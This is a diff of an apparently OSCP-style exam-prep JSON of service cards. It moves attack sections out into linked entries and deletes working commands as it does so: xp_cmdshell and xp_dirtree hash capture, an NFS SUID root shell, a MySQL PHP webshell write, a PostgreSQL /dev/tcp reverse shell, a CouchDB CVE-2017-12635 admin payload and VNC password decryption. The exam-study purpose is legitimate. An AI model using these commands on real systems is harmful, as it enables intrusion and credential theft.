-    "interpretation": "Treat the module list as the real finding - the names tell you what the box is for, and a module called backup, home or www names your next move on its own. A readable module is mined like any other file share: SSH keys, shell history, application config, database dumps. A writable module is a foothold the moment you can tell what it maps to on disk, so work that out before you write anything - the same write is a webshell in a webroot, an authorized_keys in a home directory, and nothing at all in a scratch folder. Watch the trailing slash: rsync treats src and src/ differently, and the most common reason a transfer looks empty is a missing one. If the daemon asks for a password, note the module name and move on rather than brute forcing it - rsync auth is per module and a wordlist run here almost never pays on the exam.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "priority": 11
  },
  {
   "id": "v3-sa-12",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "MSSQL enumeration (1433)",
   "description": "MSSQL is the most productive database on the exam. It answers version and identity questions before you authenticate, and a login that works is very often a login that executes.",
   "commands": [
@@ -3291,76 +2908,18 @@
     "id": "v3-wpe-12",
     "title": "Windows privilege escalation",
     "why": "where SeImpersonate on the service account leads"
-   }
-  ],
-  "attack": [
+   },
    {
+    "id": "v6-exp-mssql",
     "title": "MSSQL exploitation - xp_cmdshell, impersonation and hash capture (1433)",
-    "objective": "Turn an MSSQL login into command execution on the host, a captured NetNTLM hash, or a higher-privileged database role.",
-    "description": "MSSQL is the most reliable database foothold on OSCP. Any login at all is worth testing, because the service account is frequently over-privileged and xp_cmdshell is one statement away.",
-    "commands": [
-     {
-      "cmd": "impacket-mssqlclient <DOMAIN>/<USER>:<PASS>@$IP -windows-auth",
-      "explanation": "Log in. Drop -windows-auth for a SQL login rather than a domain one"
-     },
-     {
-      "cmd": "enable_xp_cmdshell",
-      "explanation": "Run inside the mssqlclient session. Then xp_cmdshell whoami to confirm which account you are executing as"
-     },
-     {
-      "cmd": "EXEC master..xp_dirtree '\\\\\\\\<KALI_IP>\\\\share',1,1",
-      "explanation": "Force the service account to authenticate to your responder and capture its NetNTLM hash. Works without sysadmin"
-     },
-     {
-      "cmd": "enum_impersonate",
-      "explanation": "List logins you are allowed to impersonate. EXECUTE AS LOGIN = sa is a one-line escalation when sa is listed"
-     }
-    ],
-    "expected": "mssqlclient prints a banner and an SQL> prompt on success, or Login failed for user. enable_xp_cmdshell prints a configuration changed notice. xp_dirtree hangs briefly and your responder prints a captured NetNTLM-v2 hash. enum_impersonate prints a table of logins or nothing.",
-    "interpretation": "Check what you are before you plan anything: a SELECT on IS_SRVROLEMEMBER for sysadmin returns 1 or 0 and decides your route. With sysadmin, enable xp_cmdshell and you have command execution as the SQL service account, which on lab builds is very often a local administrator or at least a SeImpersonate holder - which hands you straight to a potato privilege escalation. Without sysadmin you have two strong options before you give up. Impersonation is the first: enum_impersonate then EXECUTE AS LOGIN costs nothing and frequently gets you to sa. Hash capture is the second and is the one people forget - xp_dirtree pointed at your own SMB listener makes the service account authenticate to you, and that NetNTLM-v2 hash is crackable offline or relayable, with no database privilege required at all. Start your responder before you run it, and remember the UNC path needs doubled backslashes through the shell. If xp_cmdshell is gone rather than merely off, you are not finished: OLE Automation procedures and a SQL Agent job both reach command execution, and the Agent job is the more reliable of the two on a hardened instance because it runs as the Agent service account. Check sp_linkedservers before you leave the host. A linked server runs your query on a different machine under whatever account the link was configured with, which on an AD set is a lateral move that needs no credential of its own and is frequently the intended path.",
-    "alternatives": [
-     {
-      "cmd": "EXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE;",
-      "explanation": "When xp_cmdshell is removed rather than disabled. sp_OACreate on WScript.Shell then runs your command"
-     },
-     {
-      "cmd": "USE msdb; EXEC dbo.sp_add_job @job_name='upd'; EXEC dbo.sp_add_jobstep @job_name='upd', @step_name='s', @subsystem='CmdExec', @command='<CMD>'; EXEC dbo.sp_add_jobserver @job_name='upd'; EXEC dbo.sp_start_job @job_name='upd';",
-      "explanation": "A SQL Agent job runs as the Agent service account, often sa. The most reliable route on a locked-down instance"
-     },
-     {
-      "cmd": "SELECT distinct b.name FROM sys.server_permissions a INNER JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id WHERE a.permission_name = 'IMPERSONATE';",
-      "explanation": "Exactly who you may EXECUTE AS. If sa appears here you are one statement from sysadmin"
-     },
-     {
-      "cmd": "EXEC sp_linkedservers; EXEC ('xp_cmdshell ''whoami''') AT [<LINKED>];",
-      "explanation": "Linked servers execute on the OTHER host - one of the cleanest ways across an AD set"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "priority": 20
  },
  {
   "id": "v6-svc-oracle",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "env": "kali",
   "kind": "check",
   "title": "Oracle TNS enumeration (1521)",
@@ -3422,57 +2981,18 @@
   "links": [],
   "tools": [],
   "install": "sqlplus and odat are not installed on this Kali. odat comes from GitHub (odat.sh) and sqlplus from the Oracle Instant Client; install only if a SID and credential make it worth the time.",
-  "attack": [
+  "priority": 23,
+  "seeAlso": [
    {
+    "id": "v6-exp-oracle",
     "title": "Oracle exploitation - default accounts and file access (1521)",
-    "objective": "Establish whether a default Oracle account still works and what it reaches on the host.",
-    "description": "Oracle on an OSCP box is uncommon and almost always carries a default account. The tooling for it is not installed on this machine, which shapes what you can realistically do.",
-    "commands": [
-     {
-      "cmd": "nmap -Pn --script oracle-sid-brute -p 1521 $IP",
-      "explanation": "The SID comes first - every later step needs it and it is not usually guessable"
-     },
-     {
-      "cmd": "nmap -Pn --script oracle-brute -p 1521 --script-args oracle-brute.sid=<SID> $IP",
-      "explanation": "Default account check. scott/tiger, system/manager and dbsnmp/dbsnmp are the usual hits"
-     },
-     {
-      "cmd": "searchsploit oracle tns '<VERSION>'",
-      "explanation": "Version-specific routes, which is where most Oracle work on the exam actually ends up"
-     },
-     {
-      "cmd": "hydra -L users.txt -P pass.txt -s 1521 $IP oracle-listener",
-      "explanation": "Only after a SID is known and only with a short list"
-     }
-    ],
-    "expected": "oracle-sid-brute prints each SID it finds. oracle-brute prints valid credential pairs or Accounts: No valid accounts found. searchsploit prints a table of titles and paths, or Exploits: No Results.",
-    "interpretation": "Set expectations: Oracle is rare on OSCP and when it does appear it is usually a version-specific public exploit or a default account rather than anything clever. Get the SID, test the default accounts, and if neither lands, move on - this is not a service to lose an hour to. The practical limit on this box is tooling. There is no sqlplus and no odat installed, which rules out the usual escalation path of logging in and writing a file through the database, so your realistic routes are the nmap scripts above and whatever searchsploit names for the version. If you do get a working account, note it and try it elsewhere before trying to escalate inside Oracle - reuse is nearly always faster. Installing odat is possible but it is a large dependency chain, and that is not a decision to make for the first time during the exam.",
-    "install": "sqlplus and odat are not installed on this box. The nmap oracle-* scripts are present and are what the commands above rely on.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
-  ],
-  "priority": 23
+  ]
  },
  {
   "id": "v3-sa-8",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "NFS enumeration (2049)",
   "description": "NFS shares with open exports can give you file access or allow UID spoofing for privilege escalation.",
   "commands": [
@@ -3556,56 +3076,18 @@
   "ports": [
    "2049"
   ],
-  "attack": [
+  "priority": 10,
+  "seeAlso": [
    {
+    "id": "v6-exp-nfs",
     "title": "NFS exploitation - no_root_squash to root (2049)",
-    "objective": "Decide whether an exported share gives you file access only, or a path straight to root on the target.",
-    "description": "An NFS export with no_root_squash lets you create a file on the target as root from your own machine. Make it a SUID binary, run it over a shell you already have, and you are root.",
-    "commands": [
-     {
-      "cmd": "mkdir -p /mnt/nfs && sudo mount -t nfs -o vers=3 $IP:/<EXPORT> /mnt/nfs",
-      "explanation": "Mount the export. vers=3 avoids the identity mapping in NFSv4 that gets in the way of the trick below"
-     },
-     {
-      "cmd": "sudo cp /bin/bash /mnt/nfs/rootbash && sudo chmod 4755 /mnt/nfs/rootbash",
-      "explanation": "Plant a SUID root shell. This only works when the export is no_root_squash - your root becomes their root"
-     },
-     {
-      "cmd": "/<EXPORT_PATH_ON_TARGET>/rootbash -p",
-      "explanation": "Run from a shell on the target. -p keeps the effective uid, without it bash drops the privilege"
-     },
-     {
-      "cmd": "grep -r -n -E \"passw|secret|BEGIN .*PRIVATE KEY\" /mnt/nfs 2>/dev/null | head -40",
-      "explanation": "When root squashing is on, the export is still a file read - mine it for keys and credentials"
-     }
-    ],
-    "expected": "The mount returns silently on success, or access denied by server while mounting. The chmod succeeds only if you are mapped as root. rootbash -p prints a shell prompt where id shows euid=0 root. The grep prints matching path and line pairs.",
-    "interpretation": "This is one of very few privilege escalation paths you set up from outside the box, so check the export options the moment showmount gives them to you. no_root_squash is the whole game - with it, anything you create as root on the mount is owned by root on the target, and a SUID copy of bash is the shortest version of that. Copy bash rather than writing a C file: it needs no compiler on either end and works on every Linux you will meet on the exam. The -p flag is the step people forget, and without it the shell silently drops back to your own user and the technique looks like it failed. With root_squash on you are not stuck, you are just reading: your uid maps to nobody, so work the export as a file share and go after SSH keys, shell history and application config. An export restricted to a specific host is also a finding rather than a dead end - it tells you which machine in the set is trusted, and that is a lateral movement target.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
-  ],
-  "priority": 10
+  ]
  },
  {
   "id": "v6-svc-proxy",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "env": "kali",
   "kind": "check",
   "title": "Open proxy enumeration (3128, 1080, 8080)",
@@ -3671,58 +3153,18 @@
     "id": "v3-ref-3b",
     "title": "Proxychains configuration",
     "why": "how to point the rest of your tooling through the proxy you just found"
-   }
-  ],
-  "attack": [
+   },
    {
+    "id": "v6-exp-proxy",
     "title": "Open proxy exploitation - reaching what you could not reach (3128, 1080, 8080)",
-    "objective": "Use an open proxy to reach services bound to the target loopback or to hosts on a network you cannot route to.",
-    "description": "A proxy is not a foothold, it is reach. Its value is the internal web application or admin interface that is not exposed to you directly.",
-    "commands": [
-     {
-      "cmd": "curl -s -x http://$IP:3128 http://127.0.0.1/ -D -",
-      "explanation": "Ask the proxy for the target own loopback. This is the single highest-value request to make through one"
-     },
-     {
-      "cmd": "for p in 80 443 3000 8000 8080 8081 9000; do curl -s -o /dev/null -w \"$p %{http_code}\\n\" -x http://$IP:3128 http://127.0.0.1:$p/; done",
-      "explanation": "Sweep loopback ports through the proxy. Anything that answers is a service the port scan could never see"
-     },
-     {
-      "cmd": "curl -s -x socks5h://$IP:1080 http://<INTERNAL_IP>/ -D -",
-      "explanation": "A SOCKS proxy instead, which carries anything rather than only HTTP"
-     },
-     {
-      "cmd": "gobuster dir -u http://127.0.0.1/ --proxy http://$IP:3128 -w /usr/share/wordlists/dirb/common.txt",
-      "explanation": "Content discovery through the proxy once something on loopback answers"
-     }
-    ],
-    "expected": "A working proxy returns the response headers and body of the internal request. A refusal returns a 403 from the proxy itself with a Squid or similar error page. The port sweep prints a port and status code per line, with 000 for no answer.",
-    "interpretation": "Point the proxy at 127.0.0.1 before anything else. Administrative interfaces bound to loopback are the usual reason a proxy is on the box at all, and they are invisible to every scan you have run so far. Read the error pages carefully rather than skipping them: Squid names itself and its version in the denial, and the denial text often names the allowed destinations, which tells you what the proxy is for. Distinguish the two kinds. An HTTP proxy carries web traffic only; a SOCKS proxy on 1080 carries anything, which means you can run proxychains and reach non-web services through it. If you have SOCKS, treat this as a pivot and go to the tunnelling material rather than working here. Do not let a proxy pull you outside the engagement. Anything you reach through it still has to be in scope, and a proxy is exactly the thing that makes stepping outside scope easy to do by accident.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "priority": 33
  },
  {
   "id": "v6-svc-mysql",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "kind": "check",
   "env": "kali",
   "title": "MySQL / MariaDB enumeration (3306)",
@@ -3781,77 +3223,23 @@
     "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-mysql.html"
    }
   ],
-  "attack": [
-   {
-    "title": "MySQL exploitation - file read, file write and a webshell (3306)",
-    "objective": "Establish whether this MySQL login can read files off disk or write one into a directory that executes.",
-    "description": "MySQL gives no shell of its own. Its value is FILE privilege: reading any file the daemon can read, and writing one where a web server will run it.",
-    "commands": [
-     {
-      "cmd": "mysql -h $IP -u <USER> -p<PASS> -e 'SELECT user,host,authentication_string FROM mysql.user;'",
-      "explanation": "Dump the account table first. These hashes crack and the passwords are reused elsewhere"
-     },
-     {
-      "cmd": "mysql -h $IP -u <USER> -p<PASS> -e \"SELECT LOAD_FILE('/etc/passwd');\"",
-      "explanation": "Test file read. This is the FILE privilege check and costs one query"
-     },
-     {
-      "cmd": "mysql -h $IP -u <USER> -p<PASS> -e \"SELECT '<?php system(\\$_GET[0]); ?>' INTO OUTFILE '/var/www/html/s.php';\"",
-      "explanation": "Write a webshell. Only works when secure_file_priv is empty and you know the webroot"
-     },
-     {
-      "cmd": "mysql -h $IP -u <USER> -p<PASS> -e 'SHOW VARIABLES LIKE \"secure_file_priv\";'",
-      "explanation": "Run this before the write - it tells you whether writing is possible at all and where to"
-     }
-    ],
-    "expected": "The user table query prints a user, host and hash per row. LOAD_FILE returns the file contents or NULL when FILE privilege is missing. The OUTFILE write returns silently on success, or errors with --secure-file-priv. SHOW VARIABLES prints an empty value, a directory, or NULL for completely disabled.",
-    "interpretation": "Check secure_file_priv before anything else, because it decides the whole card in one line: empty means you can write anywhere, a directory means you can only write there and it is rarely useful, and NULL means file writing is off and only LOAD_FILE might remain. The webshell write needs the webroot path, so this card depends on web enumeration having found it - guessing /var/www/html wastes attempts on anything that is not a stock Debian build. Even with no FILE privilege the account table is worth taking every time, because the hashes crack quickly and MySQL passwords on lab boxes are reused for SSH and for the application. The UDF route to command execution exists and does work, but it needs a writable plugin directory and a compiled library, and on the exam it is almost always slower than finding the credential that MySQL just handed you and using it somewhere else. OUTFILE will not overwrite an existing file, so a write that appears to do nothing is often a name collision - pick a unique filename rather than assuming the privilege is missing. On Windows there is one further route worth knowing: writing a MOF file into the WMI mof directory gets it executed as SYSTEM on older builds, which turns a file write into the highest privilege on the box.",
-    "alternatives": [
-     {
-      "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' -e 'SELECT @@plugin_dir;'",
-      "explanation": "Where a UDF library has to land. Without a writable plugin directory the UDF route is closed"
-     },
-     {
-      "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' -e \"SELECT LOAD_FILE('C:/xampp/apache/conf/httpd.conf');\"",
-      "explanation": "On Windows, read the web server config to find the real webroot before guessing where to write"
-     },
-     {
-      "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' -e 'SHOW GRANTS;'",
-      "explanation": "Says in one line whether you hold FILE at all, which decides the rest of this stage"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
-   }
-  ],
   "seeAlso": [
    {
     "id": "v3-sa-12",
     "title": "MySQL / MSSQL / database enumeration (3306, 1433)",
     "why": "the login test this card follows"
+   },
+   {
+    "id": "v6-exp-mysql",
+    "title": "MySQL exploitation - file read, file write and a webshell (3306)",
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "priority": 21
  },
  {
   "id": "v3-sa-14b",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "RDP enumeration (3389)",
   "description": "RDP means a Windows box. Read the pre-authentication NTLM information for the hostname, domain and build, then test any credential you hold. On genuinely old systems the NSE checks below cover MS12-020; BlueKeep (CVE-2019-0708) is a separate issue and is not what the ms12-020 script tests.",
   "commands": [
@@ -3941,56 +3329,18 @@
   "ports": [
    "3389"
   ],
-  "attack": [
+  "priority": 28,
+  "seeAlso": [
    {
+    "id": "v6-exp-rdp",
     "title": "RDP exploitation - interactive logon and pass the hash (3389)",
-    "objective": "Get a desktop session with a credential you hold, and know when a hash will do instead of a password.",
-    "description": "RDP is where a credential becomes a full interactive Windows desktop. That matters when the attack you need is a GUI one, and when a console session reveals what a shell does not.",
-    "commands": [
-     {
-      "cmd": "nxc rdp $IP -u '<USER>' -p '<PASS>'",
-      "explanation": "Check the credential works before launching a client. Pwn3d! means the account can actually log on"
-     },
-     {
-      "cmd": "xfreerdp3 /v:$IP /u:<USER> /p:<PASS> /cert:ignore /dynamic-resolution +clipboard",
-      "explanation": "The session. +clipboard is what lets you paste commands in, which you will want immediately"
-     },
-     {
-      "cmd": "xfreerdp3 /v:$IP /u:<USER> /pth:<NTHASH> /cert:ignore",
-      "explanation": "Pass the hash. Needs Restricted Admin mode enabled on the target, which is not the default"
-     },
-     {
-      "cmd": "xfreerdp3 /v:$IP /u:<USER> /p:<PASS> /cert:ignore /drive:share,/home/kali/tools",
-      "explanation": "Mount a local directory into the session as a drive - the simplest file transfer into a GUI session"
-     }
-    ],
-    "expected": "nxc prints [+] with the hostname and Pwn3d! for an account permitted to log on. xfreerdp3 opens a window with the Windows desktop; a failure prints ERRCONNECT_LOGON_FAILURE or ERRCONNECT_ACCESS_DENIED for an account without Remote Desktop Users membership.",
-    "interpretation": "Test with nxc first. Launching a client against a credential that will not log on wastes a minute each time and the error codes are not always clear about why. The commonest confusion is a correct password that still fails: the account needs Remote Desktop Users membership or administrator rights, so a refusal here is often about rights rather than the password being wrong. Pass the hash over RDP is conditional in a way the other protocols are not - it needs Restricted Admin mode turned on at the target, and that is off by default, so treat a /pth failure as expected rather than as a wrong hash. Mount a drive with /drive: as a matter of course. Getting tooling into a GUI session is otherwise awkward, and the shared drive sidesteps the whole problem. BlueKeep is on the syllabus as a name, not as a technique: it is unstable, it crashes targets, and it is not an appropriate choice on the exam.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
-  ],
-  "priority": 28
+  ]
  },
  {
   "id": "v6-svc-postgres",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "env": "kali",
   "kind": "check",
   "title": "PostgreSQL enumeration (5432)",
@@ -4064,68 +3414,18 @@
     "id": "v3-web-2",
     "title": "SQL injection — PostgreSQL techniques",
     "why": "the same engine reached through a web application instead"
-   }
-  ],
-  "attack": [
+   },
    {
+    "id": "v6-exp-postgres",
     "title": "PostgreSQL exploitation - COPY FROM PROGRAM to a shell (5432)",
-    "objective": "Turn a PostgreSQL superuser login into command execution as the postgres system user.",
-    "description": "PostgreSQL has a documented feature that runs shell commands: COPY FROM PROGRAM. It needs superuser or the pg_execute_server_program role, and it is the single shortest database to foothold path on the exam.",
-    "commands": [
-     {
-      "cmd": "psql -h $IP -U <USER> -d postgres -c 'SELECT usename,usesuper FROM pg_user;'",
-      "explanation": "Find out who is superuser before planning anything. usesuper true is the whole requirement"
-     },
-     {
-      "cmd": "psql -h $IP -U <USER> -d postgres -c \"CREATE TABLE c(o text); COPY c FROM PROGRAM 'id'; SELECT * FROM c;\"",
-      "explanation": "Command execution. Replace id with your reverse shell one-liner once it works"
-     },
-     {
-      "cmd": "psql -h $IP -U <USER> -d postgres -c \"SELECT pg_read_file('/etc/passwd');\"",
-      "explanation": "File read as a fallback when the program privilege is missing but superuser-ish rights remain"
-     },
-     {
-      "cmd": "psql -h $IP -U <USER> -l",
-      "explanation": "List databases, then read each one - application credentials here are reused constantly"
-     }
-    ],
-    "expected": "The pg_user query prints a usename and usesuper column. The COPY runs and SELECT prints the command output as rows; without privilege it errors with must be superuser or a member of the pg_execute_server_program role. pg_read_file returns the file contents or a permission error.",
-    "interpretation": "Confirm superuser first, because without it the interesting half of this card is unavailable and you should spend the time reading databases instead. With it, COPY FROM PROGRAM is reliable, needs nothing installed on the target, and runs as the postgres system user - which is usually enough to read application files and often enough to find a route onward. Put your reverse shell one-liner in the PROGRAM string rather than trying to hold an interactive session through SQL; the table-and-select pattern is only there to show you output while you are testing. Default credentials carry this service more often than any exploit: postgres with the password postgres and postgres with no password at all are both common on lab builds, so try them before you go looking for a credential elsewhere. A non-superuser login still earns its time - read every database for application passwords, which are reused for SSH and the web app far more often than they should be.",
-    "alternatives": [
-     {
-      "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"COPY (SELECT '') TO PROGRAM 'bash -c \\\"bash -i >& /dev/tcp/<KALI_IP>/4444 0>&1\\\"';\"",
-      "explanation": "Straight to a reverse shell, no table needed. Start your listener first"
-     },
-     {
-      "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"SELECT * FROM pg_shadow;\"",
-      "explanation": "Hashes for every role. md5 here is md5 of password+username, so hashcat needs mode 11100 and the username"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "priority": 22
  },
  {
   "id": "v3-sa-14d",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "VNC enumeration (5900+)",
   "description": "VNC often has weak or no authentication. Direct desktop access if you can connect.",
   "commands": [
@@ -4202,63 +3502,18 @@
   "ports": [
    "5900"
   ],
-  "attack": [
+  "priority": 29,
+  "seeAlso": [
    {
+    "id": "v6-exp-vnc",
     "title": "VNC exploitation - stored passwords and open desktops (5900+)",
-    "objective": "Get onto a VNC desktop, either because it has no password or because you recovered and decrypted a stored one.",
-    "description": "VNC passwords are stored with a fixed DES key, so any passwd file you can read is a password you can recover. Some VNC servers have no password at all.",
-    "commands": [
-     {
-      "cmd": "vncviewer $IP::5900",
-      "explanation": "The direct attempt. A server with no authentication connects straight to the desktop"
-     },
-     {
-      "cmd": "nmap -Pn --script vnc-info,realvnc-auth-bypass -p 5900 $IP",
-      "explanation": "Reports the authentication types and checks the RealVNC 4.1.0 and 4.1.1 bypass"
-     },
-     {
-      "cmd": "vncpwd ./recovered.passwd",
-      "explanation": "Decrypt a stored password file taken from a share or a home directory - the key is fixed and public"
-     },
-     {
-      "cmd": "hydra -P /usr/share/wordlists/rockyou.txt -s 5900 $IP vnc",
-      "explanation": "VNC has no username, so this is a password-only run and is faster than it looks"
-     }
-    ],
-    "expected": "vncviewer either opens a desktop window, prompts for a password, or prints No matching security types. The nmap scripts print the security types and a VULNERABLE block if the bypass applies. hydra prints a password line on success.",
-    "interpretation": "A VNC session usually lands you on a desktop that is already logged in, which makes it one of the few services where access and privilege arrive together - check what user owns that desktop immediately, because on lab boxes it is frequently root or an administrator. The stored password file is the route worth remembering: .vnc/passwd in a home directory, or the equivalent registry value on Windows, is encrypted with the fixed DES key e84ad660c4721ae0, published years ago, so recovering it is instant. That file turns up in NFS and SMB shares often enough to be worth grepping for by name. There is no username, so brute forcing is a single dimension and completes far faster than an SSH run would - it is one of the few places a wordlist is a reasonable exam choice. vncpwd is not installed here; the same decryption is a few lines of Python, or use the metasploit module if your one allowed use is still unspent.",
-    "install": "vncviewer is installed. vncpwd is not packaged on this box - decrypt a recovered passwd file with a short Python script or an online-free local tool.",
-    "alternatives": [
-     {
-      "cmd": "echo -n e84ad660c4721ae0 | xxd -r -p > /tmp/vnckey && openssl enc -des-cbc -d -nopad -K e84ad660c4721ae0 -iv 0000000000000000 -in recovered.passwd",
-      "explanation": "The fixed VNC key is e84ad660c4721ae0 and has been public for years - any passwd file you can read is a password you have"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
-  ],
-  "priority": 29
+  ]
  },
  {
   "id": "v6-svc-nosql",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "env": "kali",
   "kind": "check",
   "title": "Elasticsearch / MongoDB / CouchDB enumeration (9200, 27017, 5984)",
@@ -4330,60 +3585,19 @@
     "id": "v3-web-5",
     "title": "SQL injection — NoSQL injection (MongoDB)",
     "why": "the same engine reached through a web application instead"
+   },
+   {
+    "id": "v6-exp-nosql",
+    "title": "NoSQL exploitation - CouchDB, Elasticsearch and MongoDB (5984, 9200, 27017)",
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "install": "No mongosh or mongo client is installed on this Kali — the nmap mongodb-info script covers fingerprinting, and deeper work needs a client installed first.",
-  "attack": [
-   {
-    "title": "NoSQL exploitation - CouchDB, Elasticsearch and MongoDB (5984, 9200, 27017)",
-    "objective": "Read what these datastores hold without a credential, and check the two that have real remote code execution paths.",
-    "description": "All three are frequently exposed with no authentication. CouchDB and Elasticsearch have well-known code execution routes; MongoDB mostly pays in credentials you then use elsewhere.",
-    "commands": [
-     {
-      "cmd": "curl -s http://$IP:9200/_cat/indices?v && curl -s \"http://$IP:9200/_search?pretty&size=20\"",
-      "explanation": "Elasticsearch has no auth by default. List the indices then read documents straight out of them"
-     },
-     {
-      "cmd": "curl -s http://$IP:5984/_all_dbs && curl -s http://$IP:5984/_users/_all_docs?include_docs=true",
-      "explanation": "CouchDB database list and the user documents, which carry password hashes"
-     },
-     {
-      "cmd": "curl -s -X PUT http://$IP:5984/_users/org.couchdb.user:hax -H \"Content-Type: application/json\" -d '{\"type\":\"user\",\"name\":\"hax\",\"roles\":[\"_admin\"],\"roles\":[],\"password\":\"hax\"}'",
-      "explanation": "CVE-2017-12635 - the duplicate roles key makes CouchDB admit an admin. Check the version first"
-     },
-     {
-      "cmd": "searchsploit couchdb elasticsearch mongodb",
-      "explanation": "Version-specific routes, which is how most of these end up being exploited"
-     }
-    ],
-    "expected": "The Elasticsearch calls print an index table and a JSON hit list. CouchDB prints a JSON array of database names and a rows array of user documents. A successful PUT returns a JSON ok true with the new id. searchsploit prints a results table.",
-    "interpretation": "Read before you exploit: all three of these are data stores, and on a lab box the data is usually the point. Elasticsearch indices and CouchDB databases have handed over application credentials, password hashes and personal data that resolve the machine without any exploit at all. CouchDB is the one with a clean code execution path - CVE-2017-12635 creates an admin, and from there the _config endpoint runs a command through an os_daemon or a query server. That only applies to 1.x and 2.x before 2.1.1, so check the version from the root endpoint first. Elasticsearch RCE is real but confined to very old 1.x builds through the Groovy and MVEL script endpoints - searchsploit will tell you quickly whether the version qualifies. MongoDB has no equivalent: treat it as a credential source, dump the databases, and spend the time you saved elsewhere. There is no mongo client installed here, so read it over the HTTP interface or install one deliberately.",
-    "install": "No mongosh or mongo client is installed. Elasticsearch and CouchDB are worked over HTTP with curl, which is present.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
-   }
-  ],
   "priority": 25
  },
  {
   "id": "v3-sa-14c",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "WinRM enumeration (5985, 5986)",
   "description": "WinRM gives PowerShell shells if you have valid credentials. Test every credential you find against WinRM — it's often the easiest shell on Windows.",
   "commands": [
@@ -4464,66 +3678,18 @@
    "5985",
    "5986"
   ],
-  "attack": [
+  "priority": 26,
+  "seeAlso": [
    {
+    "id": "v6-exp-winrm",
     "title": "WinRM exploitation - cashing in a Windows credential (5985, 5986)",
